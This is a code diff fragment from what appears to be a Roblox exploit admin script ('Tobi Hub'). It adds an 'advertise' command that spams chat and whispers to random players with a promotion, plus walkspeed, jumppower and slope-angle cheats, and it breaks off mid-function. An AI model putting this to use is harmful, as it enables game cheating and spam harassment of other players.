+					game:GetService("RunService").RenderStepped:Wait()
+				end
+			end
+		end
+		aliases = aliases:sub(1,#aliases-2)
+		local usage = ""
+		if CMDS.usage[i] then
+			usage = CMDS.usage[i]
+		end
+		CreateCMDLabel(cmdloop2,i,aliases,v,usage)
+	end
+	opx("-","CMDS Loaded")
+end
+function useCommand.config()
+	configframe.Visible = true
+	configframe:TweenSize(UDim2.new(0,300,0,433), Enum.EasingDirection.In, Enum.EasingStyle.Quad, .5)
+	opx("-","Config loaded")
+end
+
+local cmdAdvertise = false
+function useCommand.advertise()
+	cmdAdvertise = true
+	while cmdAdvertise do
+		local str = "Get CMD X today! Best admin GUI, supports paid executors! type in Tobi Hub on google!"
+		sayremote:FireServer(str, "All")
+		wait(math.random(1, 6)) 
+		local randomPlayer = cmdp:GetPlayers()[math.random(2,#cmdp:GetPlayers())]
+		cmdlp.Character.Humanoid:MoveTo(randomPlayer.Character.HumanoidRootPart.Position)
+		sayremote:FireServer(str, "All")
+		wait(math.random(1, 6))
+		local randomPlayer = cmdp:GetPlayers()[math.random(2,#cmdp:GetPlayers())]
+		sayremote:FireServer("/w "..randomPlayer.Name.." "..str, "All")
+		local randomPlayer = cmdp:GetPlayers()[math.random(2,#cmdp:GetPlayers())]
+		sayremote:FireServer("/w "..randomPlayer.Name.." "..str, "All")
+		local randomPlayer = cmdp:GetPlayers()[math.random(2,#cmdp:GetPlayers())]
+		sayremote:FireServer("/w "..randomPlayer.Name.." "..str, "All")
+		local randomPlayer = cmdp:GetPlayers()[math.random(2,#cmdp:GetPlayers())]
+		sayremote:FireServer("/w "..randomPlayer.Name.." "..str, "All")
+		local randomPlayer = cmdp:GetPlayers()[math.random(2,#cmdp:GetPlayers())]
+		sayremote:FireServer(str, "All")
+		wait(math.random(1, 6))
+		local randomPlayer = cmdp:GetPlayers()[math.random(2,#cmdp:GetPlayers())]
+		cmdlp.Character.Humanoid:MoveTo(randomPlayer.Character.HumanoidRootPart.Position)
+	end
+	opx("-","Now advertising Tobi Hub (Thank you!)")
+end
+
+function useCommand.unadvertise()
+	cmdAdvertise = false
+	opx("-","Stopped advertising Tobi Hub (Thank you!)")
+end
+
+function useCommand.version()
+	opx("-","Tobi Hub is currently on "..ver)
+end
+
+function useCommand.maxslopeangle()
+	if arguments[2] and cmdnum(arguments[2]) then
+		cmdlp.Character.Humanoid.MaxSlopeAngle = arguments[2]
+		opx("-","MaxSlopeAngle set to "..arguments[2])
+	else
+		cmdlp.Character.Humanoid.MaxSlopeAngle = permmaxsl
+		opx("-","MaxSlopeAngle set to "..permmaxsl)
+	end
+end
+
+function useCommand.defaultmaxslopeangle()
+	cmdlp.Character.Humanoid.MaxSlopeAngle = 89
+	opx("-","MaxSlopeAngle set to default (89)")
+end
+
+function useCommand.walkspeed()
+	if arguments[2] and cmdnum(arguments[2]) then
+		cmdlp.Character.Humanoid.WalkSpeed = arguments[2]
+		opx("-","Walkspeed set to "..arguments[2])
+	else
+		cmdlp.Character.Humanoid.WalkSpeed = permwalkspeed
+		opx("-","Walkspeed set to "..permwalkspeed)
+	end
+end
+
+function useCommand.defaultwalkspeed()
+	cmdlp.Character.Humanoid.WalkSpeed = 16
+	opx("-","Walkspeed set to default (16)")
+end
+
+function useCommand.jumppower()
+	if arguments[2] and cmdnum(arguments[2]) then
+		cmdlp.Character.Humanoid.JumpPower = arguments[2]
+		opx("-","Jumppower set to "..arguments[2])
+	else
+		cmdlp.Character.Humanoid.JumpPower = permjumppower
